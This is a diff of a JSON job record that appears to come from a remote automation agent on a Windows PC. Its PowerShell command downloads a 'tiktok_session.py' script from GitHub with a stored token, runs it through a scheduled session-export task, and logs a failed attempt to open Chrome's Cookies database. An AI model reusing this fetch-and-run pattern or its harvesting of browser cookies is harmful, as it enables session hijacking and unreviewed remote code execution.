@@ -1,10 +1,10 @@
 {
-  "id": "c851111e0738",
+  "id": "4212b6531b1f",
   "worker": "DESKTOP-RGK6JKB",
-  "at": "2026-11-29T11:13:11Z",
+  "at": "2026-11-29T11:14:05Z",
   "rc": 0,
-  "out": "--- log ---\r\n2026-11-29T18:13:15 error: PermissionError: [WinError 32] The process cannot access the file because it is being used by another process\r\n",
+  "out": "--- log ---\r\n2026-11-29T18:13:15 error: PermissionError: [WinError 32] The process cannot access the file because it is being used by another process\r\n2026-11-29T18:14:08 error: OSError: cannot open C:\\Users\\User\\AppData\\Local\\Google\\Chrome\\User Data\\Default\\Network\\Cookies\r\n",
   "err": "",
-  "seconds": 31.29,
-  "cmd": "$root = \"C:\\AX-Runtime\\pc1-agent\"\n$cfg = Get-Content -Raw \"$root\\config.json\" | ConvertFrom-Json\n$h = @{ Authorization = \"Bearer $($cfg.token)\"; Accept = \"application/vnd.github+json\"; \"User-Agent\" = \"ax-pc1\" }\n$r = Invoke-RestMethod -Uri (\"https://api.github.com/repos/\" + $cfg.repo + \"/contents/ops/pc1_agent/tiktok_session.py?ref=main\") -Headers $h -TimeoutSec 60\n[IO.File]::WriteAllBytes(\"$root\\tiktok_session.py\", [Convert]::FromBase64String(($r.content -replace \"\\s\",\"\")))\nschtasks /Run /TN AX-Session-Export | Out-Null\nStart-Sleep -Seconds 30\n\"--- log ---\"\nGet-Content \"$root\\session-export.log\" -Tail 5 -ErrorAction SilentlyContinue"
+  "seconds": 36.18,
+  "cmd": "$root = \"C:\\AX-Runtime\\pc1-agent\"\n$cfg = Get-Content -Raw \"$root\\config.json\" | ConvertFrom-Json\n$h = @{ Authorization = \"Bearer $($cfg.token)\"; Accept = \"application/vnd.github+json\"; \"User-Agent\" = \"ax-pc1\" }\n$r = Invoke-RestMethod -Uri (\"https://api.github.com/repos/\" + $cfg.repo + \"/contents/ops/pc1_agent/tiktok_session.py?ref=main\") -Headers $h -TimeoutSec 60\n[IO.File]::WriteAllBytes(\"$root\\tiktok_session.py\", [Convert]::FromBase64String(($r.content -replace \"\\s\",\"\")))\nschtasks /Run /TN AX-Session-Export | Out-Null\nStart-Sleep -Seconds 35\n\"--- log ---\"\nGet-Content \"$root\\session-export.log\" -Tail 5 -ErrorAction SilentlyContinue"
 }
